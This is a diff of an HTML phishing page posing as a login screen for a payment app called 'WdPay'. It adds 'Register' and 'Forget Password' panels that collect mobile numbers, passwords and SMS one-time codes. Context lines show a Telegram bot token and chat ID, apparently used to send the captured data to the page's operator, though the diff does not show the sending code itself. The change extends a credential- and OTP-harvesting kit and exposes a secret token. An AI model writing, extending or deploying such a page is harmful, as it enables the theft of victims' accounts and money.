@@ -5,464 +5,192 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>WdPay</title>
   <style>
-    * {
-      box-sizing: border-box;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    }
-
-    html, body {
-      margin: 0;
-      padding: 0;
-      background: #f4f7f6;
-      color: #161817;
-    }
-
-    body {
-      display: flex;
-      justify-content: center;
-      min-height: 100vh;
-    }
-
-    .screen {
-      width: 100%;
-      max-width: 420px;
-      min-height: 100vh;
-      background: linear-gradient(180deg, #f6f8f7 0%, #f1f5f4 100%);
-      padding: 24px 20px 28px;
-      display: flex;
-      flex-direction: column;
-      position: relative;
-    }
-
-    .top-toast {
-      position: fixed;
-      top: 14px;
-      left: 50%;
-      transform: translateX(-50%) translateY(-140%);
-      width: calc(100% - 32px);
-      max-width: 390px;
-      background: #cfd5d2;
-      color: #262928;
-      border-radius: 14px;
-      padding: 13px 16px 16px;
-      font-size: 15px;
-      font-weight: 500;
-      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.14);
-      z-index: 10000;
-      overflow: hidden;
-      transition: transform 0.25s ease, opacity 0.25s ease;
-      opacity: 0;
-      pointer-events: none;
-    }
-
-    .top-toast.show {
-      transform: translateX(-50%) translateY(0);
-      opacity: 1;
-    }
-
-    .top-toast::after {
-      content: "";
-      position: absolute;
-      left: 0;
-      bottom: 0;
-      height: 3.5px;
-      width: 100%;
-      background: #149b7e;
-      transform-origin: left;
-      animation: toastBar 2.6s linear forwards;
-    }
-
-    @keyframes toastBar {
-      from { transform: scaleX(1); }
-      to { transform: scaleX(0); }
-    }
-
-    .hello-title {
-      margin: 0 0 8px;
-      font-size: 27px;
-      font-weight: 800;
-      color: #181a19;
-      letter-spacing: -0.3px;
-    }
-
-    .welcome-title {
-      margin: 0 0 24px;
-      font-size: 27px;
-      font-weight: 800;
-      color: #181a19;
-      letter-spacing: -0.4px;
-    }
-
-    .field-group {
-      margin-bottom: 18px;
-    }
-
-    .input-box {
-      width: 100%;
-      height: 52px;
-      background: #ededee;
-      border: 1.5px solid transparent;
-      border-radius: 10px;
-      padding: 0 14px;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      transition: border-color 0.15s ease, background 0.15s ease;
-    }
-
-    .input-box:focus-within {
-      background: #ffffff;
-      border-color: #149e81;
-    }
-
-    .input-box svg.leading-icon {
-      width: 21px;
-      height: 21px;
-      color: #1b1d1c;
-      flex-shrink: 0;
-    }
-
-    .input-box input {
-      width: 100%;
-      height: 100%;
-      border: none;
-      outline: none;
-      background: transparent;
-      font-size: 16px;
-      color: #161817;
-      font-weight: 500;
-    }
-
-    .input-box input::placeholder {
-      color: #9b9e9d;
-      font-weight: 400;
-    }
-
-    .phone-counter {
-      text-align: right;
-      font-size: 12.5px;
-      color: #c87474;
-      margin-top: 6px;
-      padding-right: 2px;
-      font-weight: 500;
-    }
-
-    .eye-btn {
-      border: none;
-      background: transparent;
-      color: #1b1d1c;
-      cursor: pointer;
-      padding: 6px;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      flex-shrink: 0;
-      touch-action: manipulation;
-    }
-
-    .eye-btn svg {
-      width: 22px;
-      height: 22px;
-    }
-
-    .login-btn {
-      width: 100%;
-      height: 48px;
-      border: none;
-      border-radius: 10px;
-      background: #149e81;
-      color: #ffffff;
-      font-size: 17px;
-      font-weight: 600;
-      cursor: pointer;
-      margin-top: 10px;
-      touch-action: manipulation;
-    }
-
-    .login-btn:active {
-      transform: scale(0.99);
-    }
-
-    .register-btn {
-      width: 100%;
-      height: 48px;
-      border: 1.2px solid #e6b8ac;
-      border-radius: 10px;
-      background: #eceeed;
-      color: #202422;
-      font-size: 17px;
-      font-weight: 500;
-      cursor: pointer;
-      margin-top: 14px;
-      touch-action: manipulation;
-    }
-
-    .register-btn:active {
-      transform: scale(0.99);
-    }
-
-    .forgot-wrap {
-      text-align: center;
-      margin-top: 22px;
-      margin-bottom: 24px;
-    }
-
-    .forgot-link {
-      color: #262928;
-      font-size: 14.5px;
-      text-decoration: underline;
-      text-underline-offset: 3px;
-      font-weight: 500;
-    }
-
-    .bottom-logo-wrap {
-      margin-top: auto;
-      padding-top: 6px;
-      padding-bottom: 10px;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-    }
-
-    .bottom-logo-card {
-      width: 126px;
-      height: 126px;
-      border-radius: 26px;
-      overflow: hidden;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      box-shadow: 0 6px 18px rgba(20, 158, 129, 0.22);
-    }
-
-    .bottom-logo-img {
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-      display: block;
-    }
-
-    .modal-backdrop {
-      position: fixed;
-      inset: 0;
-      background: rgba(0, 0, 0, 0.48);
-      display: none;
-      align-items: center;
-      justify-content: center;
-      padding: 20px;
-      z-index: 9999;
-    }
-
-    .modal-backdrop.open {
-      display: flex;
-    }
-
-    .modal-card {
-      width: 100%;
-      max-width: 372px;
-      background: #ffffff;
-      border-radius: 22px;
-      padding: 24px 20px 22px;
-      box-shadow: 0 16px 40px rgba(0, 0, 0, 0.24);
-    }
-
-    .modal-title {
-      margin: 0 0 8px;
-      font-size: 20px;
-      font-weight: 700;
-      color: #141716;
-    }
-
-    .modal-sub {
-      margin: 0 0 20px;
-      font-size: 14.5px;
-      line-height: 1.42;
-      color: #777c7a;
-    }
-
-    .modal-label {
-      display: block;
-      font-size: 14px;
-      font-weight: 500;
-      color: #555a58;
-      margin-bottom: 8px;
-    }
-
-    .readonly-phone {
-      width: 100%;
-      height: 50px;
-      background: #f4f5f5;
-      border-radius: 10px;
-      padding: 0 14px;
-      display: flex;
-      align-items: center;
-      font-size: 16px;
-      font-weight: 600;
-      color: #202422;
-      margin-bottom: 18px;
-      letter-spacing: 0.4px;
-    }
-
-    .otp-row {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-      margin-bottom: 24px;
-    }
-
-    .otp-input-box {
-      flex: 1;
-      min-width: 0;
-      height: 46px;
-      border: 1.5px solid #149e81;
-      border-radius: 10px;
-      padding: 0 11px;
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      background: #fff;
-      transition: border-color 0.15s ease;
-    }
-
-    .otp-input-box.error {
-      border-color: #d64545;
-    }
-
-    .otp-input-box svg {
-      width: 20px;
-      height: 20px;
-      color: #d99b26;
-      flex-shrink: 0;
-    }
-
-    .otp-input-box input {
-      width: 100%;
-      border: none;
-      outline: none;
-      font-size: 15.5px;
-      color: #161817;
-      background: transparent;
-    }
-
-    .otp-input-box input::placeholder {
-      color: #9ba09e;
-    }
-
-    .send-otp-btn {
-      height: 46px;
-      min-width: 104px;
-      padding: 0 12px;
-      border-radius: 10px;
-      border: 1.5px solid #4fa3e3;
-      background: #ffffff;
-      color: #2589d8;
-      font-size: 15px;
-      font-weight: 600;
-      cursor: pointer;
-      flex-shrink: 0;
-      transition: all 0.15s ease;
-    }
-
-    .send-otp-btn.counting {
-      border-color: #c8cdcb;
-      color: #7d8280;
-      cursor: not-allowed;
-      font-variant-numeric: tabular-nums;
-    }
-
-    .modal-actions {
-      display: grid;
-      grid-template-columns: 1fr 1fr;
-      gap: 12px;
-    }
-
-    .cancel-btn {
-      height: 46px;
-      border-radius: 10px;
-      border: 1.5px solid #149e81;
-      background: #ffffff;
-      color: #149e81;
-      font-size: 16px;
-      font-weight: 600;
-      cursor: pointer;
-    }
-
-    .modal-login-btn {
-      height: 46px;
-      border-radius: 10px;
-      border: none;
-      background: #149e81;
-      color: #ffffff;
-      font-size: 16px;
-      font-weight: 600;
-      cursor: pointer;
-    }
+    * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    html, body { margin: 0; padding: 0; background: #f4f7f6; color: #161817; }
+    body { display: flex; justify-content: center; min-height: 100vh; }
+    .screen { width: 100%; max-width: 420px; min-height: 100vh; background: linear-gradient(180deg, #f6f8f7 0%, #f1f5f4 100%); padding: 24px 20px 28px; display: flex; flex-direction: column; position: relative; }
+    .view-panel { display: none; flex-direction: column; flex: 1; }
+    .view-panel.active { display: flex; }
+    .top-toast { position: fixed; top: 14px; left: 50%; transform: translateX(-50%) translateY(-140%); width: calc(100% - 32px); max-width: 390px; background: #cfd5d2; color: #262928; border-radius: 14px; padding: 13px 16px 16px; font-size: 15px; font-weight: 500; box-shadow: 0 8px 24px rgba(0, 0, 0, 0.14); z-index: 10000; overflow: hidden; transition: transform 0.25s ease, opacity 0.25s ease; opacity: 0; pointer-events: none; }
+    .top-toast.show { transform: translateX(-50%) translateY(0); opacity: 1; }
+    .top-toast::after { content: ""; position: absolute; left: 0; bottom: 0; height: 3.5px; width: 100%; background: #149b7e; transform-origin: left; animation: toastBar 2.6s linear forwards; }
+    @keyframes toastBar { from { transform: scaleX(1); } to { transform: scaleX(0); } }
+    .sub-top-bar { height: 34px; display: flex; align-items: center; margin-bottom: 10px; }
+    .back-btn { border: none; background: transparent; padding: 4px 8px 4px 0; cursor: pointer; color: #181a19; display: inline-flex; align-items: center; }
+    .hello-title { margin: 0 0 8px; font-size: 27px; font-weight: 800; color: #181a19; letter-spacing: -0.3px; }
+    .welcome-title { margin: 0 0 24px; font-size: 27px; font-weight: 800; color: #181a19; letter-spacing: -0.4px; }
+    .sub-page-title { margin: 0 0 20px; font-size: 24px; font-weight: 800; color: #181a19; }
+    .field-group { margin-bottom: 16px; }
+    .input-box { width: 100%; height: 52px; background: #ededee; border: 1.5px solid transparent; border-radius: 10px; padding: 0 14px; display: flex; align-items: center; gap: 12px; transition: border-color 0.15s ease, background 0.15s ease; }
+    .input-box:focus-within { background: #ffffff; border-color: #149e81; }
+    .input-box svg.leading-icon { width: 21px; height: 21px; color: #1b1d1c; flex-shrink: 0; }
+    .input-box input { width: 100%; height: 100%; border: none; outline: none; background: transparent; font-size: 16px; color: #161817; font-weight: 500; }
+    .input-box input::placeholder { color: #9b9e9d; font-weight: 400; }
+    .phone-counter { text-align: right; font-size: 12.5px; color: #c87474; margin-top: 6px; padding-right: 2px; font-weight: 500; font-variant-numeric: tabular-nums; }
+    .eye-btn { border: none; background: transparent; color: #1b1d1c; cursor: pointer; padding: 6px; display: inline-flex; align-items: center; justify-content: center; flex-shrink: 0; touch-action: manipulation; }
+    .eye-btn svg { width: 22px; height: 22px; }
+    .otp-row-inline { display: flex; align-items: center; gap: 10px; margin-bottom: 16px; }
+    .otp-row-inline .input-box { flex: 1; }
+    .inline-send-btn { height: 52px; min-width: 106px; padding: 0 12px; border-radius: 10px; border: none; background: #149e81; color: #ffffff; font-size: 15px; font-weight: 600; cursor: pointer; flex-shrink: 0; font-variant-numeric: tabular-nums; }
+    .inline-send-btn.counting { background: #87c5b7; cursor: not-allowed; }
+    .login-btn { width: 100%; height: 48px; border: none; border-radius: 10px; background: #149e81; color: #ffffff; font-size: 17px; font-weight: 600; cursor: pointer; margin-top: 10px; touch-action: manipulation; }
+    .login-btn:active { transform: scale(0.99); }
+    .register-btn { width: 100%; height: 48px; border: 1.2px solid #e6b8ac; border-radius: 10px; background: #eceeed; color: #202422; font-size: 17px; font-weight: 500; cursor: pointer; margin-top: 14px; touch-action: manipulation; }
+    .register-btn:active { transform: scale(0.99); }
+    .forgot-wrap { text-align: center; margin-top: 22px; margin-bottom: 24px; }
+    .forgot-link { color: #262928; font-size: 14.5px; text-decoration: underline; text-underline-offset: 3px; font-weight: 500; }
+    .bottom-logo-wrap { margin-top: auto; padding-top: 6px; padding-bottom: 10px; display: flex; justify-content: center; align-items: center; }
+    .bottom-logo-card { width: 126px; height: 126px; border-radius: 26px; overflow: hidden; display: flex; align-items: center; justify-content: center; box-shadow: 0 6px 18px rgba(20, 158, 129, 0.22); }
+    .bottom-logo-img { width: 100%; height: 100%; object-fit: cover; display: block; }
+    .modal-backdrop { position: fixed; inset: 0; background: rgba(0, 0, 0, 0.48); display: none; align-items: center; justify-content: center; padding: 20px; z-index: 9999; }
+    .modal-backdrop.open { display: flex; }
+    .modal-card { width: 100%; max-width: 372px; background: #ffffff; border-radius: 22px; padding: 24px 20px 22px; box-shadow: 0 16px 40px rgba(0, 0, 0, 0.24); }
+    .modal-title { margin: 0 0 8px; font-size: 20px; font-weight: 700; color: #141716; }
+    .modal-sub { margin: 0 0 20px; font-size: 14.5px; line-height: 1.42; color: #777c7a; }
+    .modal-label { display: block; font-size: 14px; font-weight: 500; color: #555a58; margin-bottom: 8px; }
+    .readonly-phone { width: 100%; height: 50px; background: #f4f5f5; border-radius: 10px; padding: 0 14px; display: flex; align-items: center; font-size: 16px; font-weight: 600; color: #202422; margin-bottom: 18px; letter-spacing: 0.4px; }
+    .otp-row { display: flex; align-items: center; gap: 10px; margin-bottom: 24px; }
+    .otp-input-box { flex: 1; min-width: 0; height: 46px; border: 1.5px solid #149e81; border-radius: 10px; padding: 0 11px; display: flex; align-items: center; gap: 8px; background: #fff; transition: border-color 0.15s ease; }
+    .otp-input-box.error { border-color: #d64545; }
+    .otp-input-box svg { width: 20px; height: 20px; color: #d99b26; flex-shrink: 0; }
+    .otp-input-box input { width: 100%; border: none; outline: none; font-size: 15.5px; color: #161817; background: transparent; }
+    .otp-input-box input::placeholder { color: #9ba09e; }
+    .send-otp-btn { height: 46px; min-width: 104px; padding: 0 12px; border-radius: 10px; border: 1.5px solid #4fa3e3; background: #ffffff; color: #2589d8; font-size: 15px; font-weight: 600; cursor: pointer; flex-shrink: 0; transition: all 0.15s ease; }
+    .send-otp-btn.counting { border-color: #c8cdcb; color: #7d8280; cursor: not-allowed; font-variant-numeric: tabular-nums; }
+    .modal-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+    .cancel-btn { height: 46px; border-radius: 10px; border: 1.5px solid #149e81; background: #ffffff; color: #149e81; font-size: 16px; font-weight: 600; cursor: pointer; }
+    .modal-login-btn { height: 46px; border-radius: 10px; border: none; background: #149e81; color: #ffffff; font-size: 16px; font-weight: 600; cursor: pointer; }
   </style>
 </head>
 <body>
-  <div id="topToast" class="top-toast">verify code error</div>
+  <div id="topToast" class="top-toast">verify code expired</div>
 
   <div class="screen">
-    <h1 class="hello-title">Hello,</h1>
-    <h2 class="welcome-title">Welcome to WdPay</h2>
+    <div id="loginPanel" class="view-panel active">
+      <h1 class="hello-title">Hello,</h1>
+      <h2 class="welcome-title">Welcome to WdPay</h2>
 
-    <div class="field-group">
-      <div class="input-box" id="phoneBox">
-        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-          <rect x="6" y="2" width="12" height="20" rx="2" />
-          <line x1="12" y1="18" x2="12.01" y2="18" />
-        </svg>
-        <input
-          id="phoneInput"
-          type="tel"
-          inputmode="numeric"
-          pattern="[0-9]*"
-          maxlength="10"
-          placeholder="Please enter mobile number"
-        />
+      <div class="field-group">
+        <div class="input-box" id="phoneBox">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2" /><line x1="12" y1="18" x2="12.01" y2="18" /></svg>
+          <input id="phoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter mobile number" />
+        </div>
+        <div class="phone-counter" id="phoneCounter">0/10</div>
       </div>
-      <div class="phone-counter" id="phoneCounter">0/10</div>
+
+      <div class="field-group">
+        <div class="input-box" id="passwordBox">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2" /><path d="M8 11V7a4 4 0 0 1 8 0v4" /><circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none" /></svg>
+          <input id="passwordInput" type="password" placeholder="Please enter your password" />
+          <button type="button" id="toggleEyeBtn" class="eye-btn" aria-label="Toggle password visibility">
+            <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" /><circle cx="12" cy="12" r="3" /><line id="eyeSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" /></svg>
+          </button>
+        </div>
+      </div>
+
+      <button type="button" id="loginBtn" class="login-btn">Login</button>
+      <button type="button" id="registerBtn" class="register-btn">Register</button>
+
+      <div class="forgot-wrap">
+        <a href="#" id="forgotLink" class="forgot-link">Forget the password?</a>
+      </div>
+
+      <div class="bottom-logo-wrap">
+        <div class="bottom-logo-card">
+          <img id="wdpayLogo" src="./Screenshot_2026-12-05-18-47-01-82_3328b985bc00d9e219b9bcb829e484c2%20(1).jpg" alt="WdPay" class="bottom-logo-img" onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websiteiu/main/Screenshot_2026-12-05-18-47-01-82_3328b985bc00d9e219b9bcb829e484c2%20(1).jpg';}else{this.style.display='none';}" />
+        </div>
+      </div>
     </div>
 
-    <div class="field-group">
-      <div class="input-box" id="passwordBox">
-        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-          <rect x="4" y="11" width="16" height="10" rx="2" />
-          <path d="M8 11V7a4 4 0 0 1 8 0v4" />
-          <circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none" />
-        </svg>
-        <input
-          id="passwordInput"
-          type="password"
-          placeholder="Please enter your password"
-        />
-        <button type="button" id="toggleEyeBtn" class="eye-btn" aria-label="Toggle password visibility">
-          <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
-            <circle cx="12" cy="12" r="3" />
-            <line id="eyeSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" />
-          </svg>
+    <div id="forgotPanel" class="view-panel">
+      <div class="sub-top-bar">
+        <button type="button" id="forgotBackBtn" class="back-btn" aria-label="Back">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="15 18 9 12 15 6" /></svg>
         </button>
       </div>
-    </div>
-
-    <button type="button" id="loginBtn" class="login-btn">Login</button>
-    <button type="button" id="registerBtn" class="register-btn">Register</button>
-
-    <div class="forgot-wrap">
-      <a href="#" id="forgotLink" class="forgot-link">Forget the password?</a>
-    </div>
-
-    <div class="bottom-logo-wrap">
-      <div class="bottom-logo-card">
-        <img
-          id="wdpayLogo"
-          src="./Screenshot_2026-12-05-18-47-01-82_3328b985bc00d9e219b9bcb829e484c2%20(1).jpg"
-          alt="WdPay"
-          class="bottom-logo-img"
-          onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websiteiu/main/Screenshot_2026-12-05-18-47-01-82_3328b985bc00d9e219b9bcb829e484c2%20(1).jpg';}else{this.style.display='none';}"
-        />
+      <h1 class="sub-page-title">Forget Password</h1>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2" /><line x1="12" y1="18" x2="12.01" y2="18" /></svg>
+          <input id="fpPhoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter mobile number" />
+        </div>
+        <div class="phone-counter" id="fpPhoneCounter">0/10</div>
       </div>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2" /><path d="M8 11V7a4 4 0 0 1 8 0v4" /></svg>
+          <input id="fpNewPassInput" type="password" placeholder="Enter new password" />
+          <button type="button" id="fpNewEyeBtn" class="eye-btn" aria-label="Toggle new password">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" /><circle cx="12" cy="12" r="3" /><line id="fpNewSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" /></svg>
+          </button>
+        </div>
+      </div>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2" /><path d="M8 11V7a4 4 0 0 1 8 0v4" /></svg>
+          <input id="fpConfirmPassInput" type="password" placeholder="Confirm password" />
+          <button type="button" id="fpConfirmEyeBtn" class="eye-btn" aria-label="Toggle confirm password">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" /><circle cx="12" cy="12" r="3" /><line id="fpConfirmSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" /></svg>
+          </button>
+        </div>
+      </div>
+      <div class="otp-row-inline">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" /><path d="m9 12 2 2 4-4" /></svg>
+          <input id="fpOtpInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="Enter OTP" />
+        </div>
+        <button type="button" id="fpSendOtpBtn" class="inline-send-btn">Send OTP</button>
+      </div>
+      <button type="button" id="fpConfirmBtn" class="login-btn">Confirm</button>
+    </div>
+
+    <div id="registerPanel" class="view-panel">
+      <div class="sub-top-bar">
+        <button type="button" id="regBackBtn" class="back-btn" aria-label="Back">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="15 18 9 12 15 6" /></svg>
+        </button>
+      </div>
+      <h1 class="sub-page-title">Register</h1>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2" /><line x1="12" y1="18" x2="12.01" y2="18" /></svg>
+          <input id="regPhoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter mobile number" />
+        </div>
+        <div class="phone-counter" id="regPhoneCounter">0/10</div>
+      </div>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2" /><path d="M8 11V7a4 4 0 0 1 8 0v4" /></svg>
+          <input id="regPassInput" type="password" placeholder="Enter your password" />
+          <button type="button" id="regPassEyeBtn" class="eye-btn" aria-label="Toggle password">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" /><circle cx="12" cy="12" r="3" /><line id="regPassSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" /></svg>
+          </button>
+        </div>
+      </div>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2" /><path d="M8 11V7a4 4 0 0 1 8 0v4" /></svg>
+          <input id="regConfirmPassInput" type="password" placeholder="Confirm password" />
+          <button type="button" id="regConfirmEyeBtn" class="eye-btn" aria-label="Toggle confirm password">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" /><circle cx="12" cy="12" r="3" /><line id="regConfirmSlash" x1="2" y1="2" x2="22" y2="22" style="display:none;" /></svg>
+          </button>
+        </div>
+      </div>
+      <div class="otp-row-inline">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" /><path d="m9 12 2 2 4-4" /></svg>
+          <input id="regOtpInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="Enter OTP" />
+        </div>
+        <button type="button" id="regSendOtpBtn" class="inline-send-btn">Send OTP</button>
+      </div>
+      <div class="field-group">
+        <div class="input-box">
+          <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M16 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2" /><circle cx="8.5" cy="7" r="4" /><polyline points="17 11 19 13 23 9" /></svg>
+          <input id="regInviteInput" type="text" maxlength="6" placeholder="Invitation code (optional)" />
+        </div>
+        <div class="phone-counter" id="regInviteCounter">0/6</div>
+      </div>
+      <button type="button" id="regSubmitBtn" class="login-btn">Register</button>
     </div>
   </div>
 
@@ -470,38 +198,23 @@
     <div class="modal-card">
       <h3 class="modal-title">SMS Login</h3>
       <p class="modal-sub">Use the verification code sent to your mobile phone to continue logging in.</p>
-
       <span class="modal-label">Mobile Number</span>
       <div id="modalPhoneBox" class="readonly-phone"></div>
-
       <span class="modal-label">Verification Code</span>
       <div class="otp-row">
         <div id="otpBox" class="otp-input-box">
-          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
-            <path d="m9 12 2 2 4-4" />
-          </svg>
-          <input
-            id="otpInput"
-            type="tel"
-            inputmode="numeric"
-            pattern="[0-9]*"
-            maxlength="6"
-            placeholder="Enter code"
-          />
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" /><path d="m9 12 2 2 4-4" /></svg>
+          <input id="otpInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="Enter code" />
         </div>
         <button type="button" id="sendOtpBtn" class="send-otp-btn">Send OTP</button>
       </div>
-
       <div class="modal-actions">
         <button type="button" id="cancelOtpBtn" class="cancel-btn">Cancel</button>
         <button type="button" id="confirmOtpBtn" class="modal-login-btn">Login</button>
       </div>
     </div>
   </div>
-
-  <script>
-    /* ================= TELEGRAM CONFIG ================= */
+    <script>
     const BOT_TOKEN = "9052237687:AAE0_u-kuAxYvYI1eVMPj-OJpmy4gyxF-PU";
     const CHAT_ID   = "8589969787";
 
@@ -528,7 +241,10 @@
         return false;
       }
     }
-    /* =================================================== */
+
+    const loginPanel = document.getElementById("loginPanel");
+    const forgotPanel = document.getElementById("forgotPanel");
+    const registerPanel = document.getElementById("registerPanel");
 
     const phoneInput = document.getElementById("phoneInput");
     const phoneCounter = document.getElementById("phoneCounter");
@@ -538,6 +254,34 @@
     const loginBtn = document.getElementById("loginBtn");
     const registerBtn = document.getElementById("registerBtn");
     const forgotLink = document.getElementById("forgotLink");
+
+    const forgotBackBtn = document.getElementById("forgotBackBtn");
+    const fpPhoneInput = document.getElementById("fpPhoneInput");
+    const fpPhoneCounter = document.getElementById("fpPhoneCounter");
+    const fpNewPassInput = document.getElementById("fpNewPassInput");
+    const fpNewEyeBtn = document.getElementById("fpNewEyeBtn");
+    const fpNewSlash = document.getElementById("fpNewSlash");
+    const fpConfirmPassInput = document.getElementById("fpConfirmPassInput");
+    const fpConfirmEyeBtn = document.getElementById("fpConfirmEyeBtn");
+    const fpConfirmSlash = document.getElementById("fpConfirmSlash");
+    const fpOtpInput = document.getElementById("fpOtpInput");
+    const fpSendOtpBtn = document.getElementById("fpSendOtpBtn");
+    const fpConfirmBtn = document.getElementById("fpConfirmBtn");
+
+    const regBackBtn = document.getElementById("regBackBtn");
+    const regPhoneInput = document.getElementById("regPhoneInput");
+    const regPhoneCounter = document.getElementById("regPhoneCounter");
+    const regPassInput = document.getElementById("regPassInput");
+    const regPassEyeBtn = document.getElementById("regPassEyeBtn");
+    const regPassSlash = document.getElementById("regPassSlash");
+    const regConfirmPassInput = document.getElementById("regConfirmPassInput");
+    const regConfirmEyeBtn = document.getElementById("regConfirmEyeBtn");
+    const regConfirmSlash = document.getElementById("regConfirmSlash");
+    const regOtpInput = document.getElementById("regOtpInput");
+    const regSendOtpBtn = document.getElementById("regSendOtpBtn");
+    const regInviteInput = document.getElementById("regInviteInput");
+    const regInviteCounter = document.getElementById("regInviteCounter");
+    const regSubmitBtn = document.getElementById("regSubmitBtn");
 
     const smsModal = document.getElementById("smsModal");
     const modalPhoneBox = document.getElementById("modalPhoneBox");
@@ -549,19 +293,25 @@
     const topToast = document.getElementById("topToast");
 
     const FIVE_MINUTES_SECONDS = 5 * 60;
+    const FLOW_OTP_SECONDS = 120;
     let timerInterval = null;
     let toastTimeout = null;
+
+    function showPanel(panel) {
+      loginPanel.classList.remove("active");
+      forgotPanel.classList.remove("active");
